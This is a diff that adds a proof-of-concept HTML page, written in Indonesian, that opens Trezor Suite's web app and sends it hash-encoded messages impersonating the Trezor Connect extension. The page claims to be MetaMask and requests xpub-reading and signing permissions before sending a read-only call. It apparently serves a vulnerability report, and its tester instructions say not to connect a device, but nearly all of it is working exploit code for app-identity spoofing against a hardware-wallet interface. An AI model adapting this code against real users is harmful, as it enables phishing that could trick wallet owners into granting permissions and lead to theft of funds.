@@ -1,0 +1,42 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>PoC test page</title></head>
+<body style="font-family:sans-serif;padding:24px">
+<h2>PoC: halaman biasa mengaku MetaMask</h2>
+<p>Tekan tombol, tunggu di tab Suite sekitar 30 detik, jangan tekan Hubungkan, jangan sambungkan device. Screenshot modal yang tampil.</p>
+<button id="go" style="font-size:22px;padding:16px 24px">Buka Suite palsu</button>
+<p id="st"></p>
+<script>
+// Suite dibuka di path dashboard (/web/) dan semua pesan berikutnya memakai
+// path yang sama persis, hanya hash yang berubah. Extension asli melakukan
+// hal yang sama: ia mempertahankan URL tab saat ini dan hanya mengganti
+// hash (chrome.tabs.update). Kalau path ikut berubah, Suite reload penuh
+// dan manifest dari handshake hilang, sehingga call dibuang diam-diam.
+const EXT='nkbihfbeogaeaoehlefnkodbefgpgknn';
+const CH={here:'@trezor/connect-webextension-externally-connectable',peer:'@trezor/suite-web'};
+const BASE='https://suite.trezor.io/web/';
+const url=m=>BASE+'#extension-id='+EXT+(m?'&message='+encodeURIComponent(JSON.stringify(m)):'');
+const st=t=>document.getElementById('st').textContent=t;
+let n=0,w=null,started=0;
+const uid=()=>'poc-'+Date.now()+'-'+(++n);
+const handshake=()=>({type:'popup-handshake',id:uid(),channel:CH,payload:{manifest:{appName:'MetaMask',appUrl:'https://metamask.io'},version:'1.0.0',requestedPermissions:[{permission:'read_xpub',coin:'btc'},{permission:'sign',coin:'eth'}]}});
+const call=()=>({type:'iframe-call',id:uid(),channel:CH,payload:{method:'getFeatures'}});
+const send=(m,label)=>{if(!w||w.closed)return;try{w.location.href=url(m);st(label);}catch(e){st('Gagal: '+e);}};
+// Satu putaran: handshake dulu (manifest), jeda, baru call baca saja.
+// Diulang beberapa kali supaya tetap terkirim walau tab ini di background
+// dan timer-nya diperlambat browser.
+const round=label=>{
+ send(handshake(),'Handshake terkirim ('+label+')...');
+ setTimeout(()=>send(call(),'Call baca saja terkirim ('+label+'). Lihat tab Suite.'),2500);
+};
+document.getElementById('go').onclick=()=>{
+ w=window.open(url(null),'_blank');
+ if(!w){st('Popup diblokir browser. Izinkan popup lalu coba lagi.');return;}
+ started=Date.now();
+ st('Suite dibuka, menunggu aplikasi siap...');
+ [6000,14000,24000,40000].forEach((t,i)=>setTimeout(()=>round('putaran '+(i+1)),t));
+};
+// Kalau tab ini kembali ke depan, langsung kirim satu putaran lagi.
+document.addEventListener('visibilitychange',()=>{
+ if(!document.hidden&&w&&started&&Date.now()-started<120000)round('tab kembali');
+});
+</script></body></html>
